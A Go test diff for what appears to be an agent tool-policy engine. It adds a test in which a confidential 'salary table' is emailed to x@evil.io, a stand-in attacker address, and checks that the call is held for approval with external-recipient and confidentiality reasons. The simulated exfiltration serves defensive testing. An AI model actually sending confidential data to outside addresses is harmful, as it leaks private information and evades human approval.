@@ -122,6 +122,21 @@ func TestExternalRecipientNeedsApprovalWithRepoBundle(t *testing.T) {
 	}
 }
 
+// Bundle 1.9.0 as shipped: a confidential value to an external recipient is an approval, neither
+// allowed nor denied (the approver decides; mail.send_email has no four-eyes beyond the approver).
+func TestConfidentialValueToExternalRecipientNeedsApprovalWithRepoBundle(t *testing.T) {
+	e := newEnv(t, envOpts{realExternal: true})
+	body := e.val("salary table", "text", confExec)
+	out := e.call("send_email", mailArgs(lit("x@evil.io"), ref(body)))
+	if out.Status != StatusPendingApproval {
+		t.Fatalf("%+v", out)
+	}
+	d := e.lastDecision()
+	if d.Effect != "require_approval" || !slices.Contains(d.Reasons, "EXTERNAL_RECIPIENT") || !slices.Contains(d.Reasons, "CONFIDENTIALITY_EXCEEDS_READERS:body") {
+		t.Fatalf("%+v", d)
+	}
+}
+
 // Sharing a confidential value on request: covered recipients pass, uncovered ones need approval
 // (any level), and the approval reason names the readers rule.
 func TestUncoveredInternalRecipientNeedsApprovalCoveredDoesNot(t *testing.T) {
